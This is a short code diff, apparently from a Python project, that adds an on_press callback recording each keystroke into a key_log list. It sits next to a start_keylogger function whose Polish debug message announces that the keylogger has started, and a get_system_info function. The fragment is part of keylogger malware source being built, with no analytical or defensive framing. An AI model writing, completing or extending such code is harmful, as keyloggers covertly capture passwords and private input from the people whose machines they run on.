@@ -153,6 +153,12 @@ def get_system_info():
 
     return system_info
 
+def on_press(key):
+    try:
+        key_log.append(format_key(key))
+    except AttributeError:
+        pass
+
 def start_keylogger():
     print("Keylogger wystartował")  # Debug!
     listener = keyboard.Listener(on_press=on_press)
